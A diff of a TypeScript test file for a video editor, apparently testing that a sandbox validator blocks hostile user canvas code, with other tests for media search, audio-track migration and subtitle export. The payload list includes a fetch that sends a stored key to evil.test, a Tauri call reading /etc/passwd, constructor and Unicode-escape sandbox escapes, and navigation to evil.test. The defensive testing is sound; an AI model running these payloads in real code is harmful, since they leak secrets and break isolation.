@@ -1,9 +1,17 @@
 import { describe, expect, it } from "vitest";
 import { searchProjectMedia, summarizeMediaForPrompt } from "./agent";
-import { validateCustomCanvasSandbox } from "./canvasSandbox";
+import {
+  assertSafeSandboxKey,
+  instrumentCustomCanvasCode,
+  SANDBOX_KEY_GUARD_PARAM,
+  SANDBOX_SHADOWED_GLOBALS,
+  validateCustomCanvasSandbox,
+} from "./canvasSandbox";
+import { auditCustomCanvasCode } from "./critic";
+import { normalizeProjectDetachedAudioTracks } from "./diffUtils";
 import { compileMotionTemplateToCode, MOTION_TEMPLATES } from "./motionTemplates";
 import { exportTimelineToSrt, smartAutoReframeTimeline } from "./studioFeatures";
-import type { MediaAsset, Timeline } from "./types";
+import type { MediaAsset, Project, Timeline } from "./types";
 
 function makeEvalAsset(id: string, caption: string, extra?: Partial<MediaAsset["signals"]>): MediaAsset {
   return {
@@ -57,8 +65,8 @@ describe("CustomCanvas static security sandbox", () => {
     expect(validateCustomCanvasSandbox(customOk)).toEqual({ ok: true });
   });
 
-  it("blocks DOM, network, Tauri IPC, eval, dynamic import, and prototype/constructor escapes", () => {
-    const attacks = [
+  it("blocks DOM, network, Tauri IPC, eval, dynamic import, Unicode/regex bypasses, and computed constructor escapes", () => {
+    const staticAttacks = [
       'fetch("https://evil.test/exfil?k=" + localStorage.getItem("key"))',
       'window.__TAURI_INTERNALS__.invoke("read_file", { path: "/etc/passwd" })',
       'const g = "".constructor.constructor("return this")();',
@@ -68,12 +76,149 @@ describe("CustomCanvas static security sandbox", () => {
       'document.cookie = "x=1";',
       'while(true) { ctx.fillRect(0, 0, 1, 1); }',
       'setTimeout(() => {}, 10);',
+      'const w = ctx.canvas.ownerDocument.defaultView;',
+      'const u = wind\\u006fw;',
+      '\\u0065val("1+1");',
+      "const r = /'/; window.alert(1); // '",
+      'const { ["con"+"structor"]: F } = ()=>{};',
+      'top.location = "https://evil.test";',
+      'open("https://evil.test");',
+      'navigation.navigate("https://evil.test");',
+      'new FontFace("x", "url(https://evil.test/a)").load();',
+      'new RTCPeerConnection({ iceServers: [] });',
+      'opener.postMessage("x", "*");',
     ];
-    for (const payload of attacks) {
+    for (const payload of staticAttacks) {
       const res = validateCustomCanvasSandbox(payload);
-      expect(res.ok, `Expected payload to be blocked: ${payload}`).toBe(false);
+      expect(res.ok, `Expected payload to be blocked statically: ${payload}`).toBe(false);
       expect(res.reason).toBeTruthy();
     }
+
+    // Dynamic computed string-concatenation bypass MUST be blocked at runtime via __ovk instrumentation!
+    const dynAttack = `
+      const F = (()=>{})["con" + "structor"];
+      return F("return 42")();
+    `;
+    const inst = instrumentCustomCanvasCode(dynAttack);
+    expect(inst.ok).toBe(true);
+    if (inst.ok) {
+      const fn = new Function(
+        "ctx",
+        "w",
+        "h",
+        "t",
+        "dur",
+        "p",
+        "accent",
+        "fx",
+        SANDBOX_KEY_GUARD_PARAM,
+        ...SANDBOX_SHADOWED_GLOBALS,
+        `"use strict";\n${inst.code}`
+      );
+      expect(() => fn({}, 1920, 1080, 1, 3, 0.3, "#fff", {}, assertSafeSandboxKey)).toThrow(
+        /Blocked unsafe dynamic property access 'constructor'/
+      );
+    }
+
+    // TOCTOU stateful toString() object can never swap from safe to "constructor"
+    let calls = 0;
+    const toctouKey = {
+      toString() {
+        return calls++ === 0 ? "constructor" : "safe";
+      },
+    };
+    expect(() => assertSafeSandboxKey(toctouKey)).toThrow(/constructor/);
+  });
+
+  it("validates `const progress = ...` overlays cleanly in auditCustomCanvasCode without false positives", () => {
+    const tl: Timeline = {
+      id: "tl_audit",
+      name: "main",
+      width: 1920,
+      height: 1080,
+      fps: 30,
+      video_clips: [],
+      audio_clips: [],
+      markers: [],
+      overlays: [
+        {
+          id: "ov1",
+          kind: "custom_canvas",
+          timeline_start: 0,
+          duration: 3,
+          text: "Progress Bar",
+          x: 0.5,
+          y: 0.5,
+          font_size: 40,
+          color: "#fff",
+          bg_color: "transparent",
+          animation: "fade",
+          render_code: `
+            const progress = fx.easeOut(p);
+            ctx.fillStyle = accent;
+            ctx.fillRect(100, 100, 400 * progress, 24);
+          `,
+        },
+      ],
+    };
+    const issues = auditCustomCanvasCode(tl);
+    expect(issues.filter((i) => i.severity === "critical")).toHaveLength(0);
+  });
+
+  it("supports single-char and unspaced CJK queries in searchProjectMedia", () => {
+    const cjkBin: MediaAsset[] = [
+      makeEvalAsset("v01", "富士山雪景航拍", { hook_score: 9 }),
+      makeEvalAsset("v02", "夕阳下的海边冲浪慢动作", { hook_score: 8 }),
+      makeEvalAsset("v03", "城市地铁站人流", { hook_score: 4 }),
+    ];
+    const snow = searchProjectMedia(cjkBin, { query: "雪" });
+    expect(snow.total_matches).toBe(1);
+    expect(snow.matches[0]!.id).toBe("v01");
+
+    const surf = searchProjectMedia(cjkBin, { query: "夕阳海边冲浪" });
+    expect(surf.total_matches).toBe(1);
+    expect(surf.matches[0]!.id).toBe("v02");
+  });
+
+  it("migrates legacy detached video audio on track 1 to A3+ via normalizeProjectDetachedAudioTracks", () => {
+    const vidAsset = makeEvalAsset("v01", "Interview clip");
+    const proj: Project = {
+      version: 1,
+      name: "Legacy",
+      root_dir: "/tmp",
+      project_dir: "/tmp/p1.vproj",
+      assets: [vidAsset],
+      active_branch: "main",
+      branches: {
+        main: {
+          id: "tl1",
+          name: "main",
+          width: 1920,
+          height: 1080,
+          fps: 30,
+          video_clips: [],
+          audio_clips: [
+            {
+              id: "au-det-c01",
+              asset_id: "v01",
+              track: 1,
+              timeline_start: 2,
+              source_in: 0,
+              duration: 5,
+              volume: 1,
+              fade_in: 0,
+              fade_out: 0,
+              duck_under_speech: false,
+            },
+          ],
+          overlays: [],
+          markers: [],
+        },
+      },
+      duel_cards: [],
+    };
+    const migrated = normalizeProjectDetachedAudioTracks(proj);
+    expect(migrated.branches.main!.audio_clips[0]!.track).toBe(3);
   });
 
   it("scales large Media Bins (>24 assets) cleanly and retrieves exact clips via searchProjectMedia", () => {
@@ -196,6 +341,7 @@ describe("CustomCanvas static security sandbox", () => {
           timeline_start: 4.0,
           duration: 2.5,
           text: "Let's explore the city.",
+          subtext: "caption:pop",
           x: 0.5,
           y: 0.86,
           font_size: 36,
@@ -208,5 +354,6 @@ describe("CustomCanvas static security sandbox", () => {
     const srt = exportTimelineToSrt(tl);
     expect(srt).toContain("1\n00:00:00,500 --> 00:00:03,750\nHello from Berlin!\n你好柏林");
     expect(srt).toContain("2\n00:00:04,000 --> 00:00:06,500\nLet's explore the city.");
+    expect(srt).not.toContain("caption:pop");
   });
 });
